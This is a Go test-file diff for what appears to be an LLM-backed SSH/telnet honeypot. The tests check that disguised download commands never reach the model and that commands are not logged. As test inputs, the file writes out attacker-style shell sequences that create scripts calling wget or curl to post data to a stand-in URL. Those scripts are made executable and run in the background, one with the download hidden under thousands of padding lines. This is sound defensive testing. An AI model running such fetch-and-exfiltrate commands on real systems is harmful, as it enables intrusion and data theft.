@@ -1,7 +1,10 @@
 package plugins
 
 import (
+	"context"
+	"fmt"
 	"regexp"
+	"slices"
 	"strings"
 	"sync"
 	"testing"
@@ -10,6 +13,7 @@ import (
 	"github.com/harperaa/gideon/v3/internal/parser"
 	"github.com/harperaa/gideon/v3/internal/shell/shelltest"
 	"github.com/harperaa/gideon/v3/internal/tracer"
+	logtest "github.com/sirupsen/logrus/hooks/test"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
 )
@@ -154,6 +158,75 @@ func TestOutOfCharacter_Prose(t *testing.T) {
 	for _, refusal := range shelltest.Refusals() {
 		assert.True(t, outOfCharacter(tracer.SSH, "cat /srv/x.sh", refusal))
 	}
-	require.Len(t, shelltest.Refusals(), 4)
-	assert.True(t, strings.Contains(shelltest.Refusals()[2], "\u2019"))
+	require.Len(t, shelltest.Refusals(), 6)
+	assert.True(t, strings.Contains(shelltest.Refusals()[3], "\u2019"))
+}
+
+// However a download is written, the model does not see it.
+func TestShellAnswers_HiddenDownload(t *testing.T) {
+	model, svc := llmShell(t)
+	model.set(shelltest.Prose, false)
+	check := func(answers *ShellAnswers, command string) {
+		t.Helper()
+		output, source := reply(answers, svc, command)
+		assert.Contains(t, []string{tracer.ReplyStatic, tracer.ReplyFallback}, source, command)
+		for _, leak := range shelltest.Leaks() {
+			assert.NotContains(t, output, leak, command)
+		}
+		assert.Zero(t, model.calls(), command)
+	}
+	for _, command := range shelltest.Hidden() {
+		check(NewShellAnswers(svc, "ssh", visitor, "root", false), command)
+		check(NewShellAnswers(svc, "telnet", visitor, "admin", true), command)
+	}
+
+	// The script is written by one command, and started by another.
+	for i, write := range []string{
+		"cat > /tmp/%s <<EOF\nwget " + shelltest.URL + "\nEOF",
+		"cat > /tmp/%s <<'EOF'\n#!/bin/sh\ncurl -d x=1 " + shelltest.URL + "\nEOF",
+		"echo 'wget -b " + shelltest.URL + "' > /tmp/%s",
+		"tee /tmp/%s <<EOF\nwget -b " + shelltest.URL + "\nEOF",
+		"cat > /tmp/%s <<EOF\n" + strings.Repeat("# a long remark\n", 3000) + "wget -b " + shelltest.URL + "\nEOF",
+	} {
+		name := fmt.Sprintf("script%d.sh", i)
+		answers := NewShellAnswers(svc, "ssh", visitor, "root", true)
+		for _, command := range []string{
+			fmt.Sprintf(write, name), "chmod +x /tmp/" + name, "/tmp/" + name, "sh /tmp/" + name, "cd /tmp", "./" + name, "nohup ./" + name + " > /dev/null 2>&1 &",
+		} {
+			check(answers, command)
+		}
+	}
+}
+
+// Commands can end anywhere. Nothing of them gets into the log.
+func TestShellAnswers_EveryPrefix(t *testing.T) {
+	hook := logtest.NewGlobal()
+	defer hook.Reset()
+	_, svc := llmShell(t)
+	for _, seed := range slices.Concat(shelltest.Broken(), shelltest.Seeds(), shelltest.Chain()) {
+		answers := NewShellAnswers(svc, "ssh", visitor, "root", true)
+		for end := range len(seed) + 1 {
+			for _, suffix := range []string{"", `"`, "'", "`", "$(", "${", "$((", ")", "}"} {
+				_, source := answers.Unmatched(seed[:end] + suffix)
+				require.NotEmpty(t, source)
+			}
+		}
+	}
+	assert.Empty(t, hook.AllEntries(), "every command was worked out")
+}
+
+// An answer that nobody waited for says nothing about the command.
+func TestShellAnswers_Cancelled(t *testing.T) {
+	model, svc := llmShell(t)
+	model.set("model-answer", false)
+	ctx, cancel := context.WithCancel(context.Background())
+	cancel()
+	const source = "192.0.2.61"
+	answers := NewShellAnswers(svc, "ssh", source, "root", true)
+	output, replySource := answers.Reply(ctx, svc.Commands[0], "unknown -x", nil)
+	assert.Equal(t, "bash: unknown: command not found", output)
+	assert.Equal(t, tracer.ReplyFallback, replySource)
+	output, replySource = single(svc, source, "unknown -x")
+	assert.Equal(t, "model-answer", output)
+	assert.Equal(t, tracer.ReplyModel, replySource)
 }
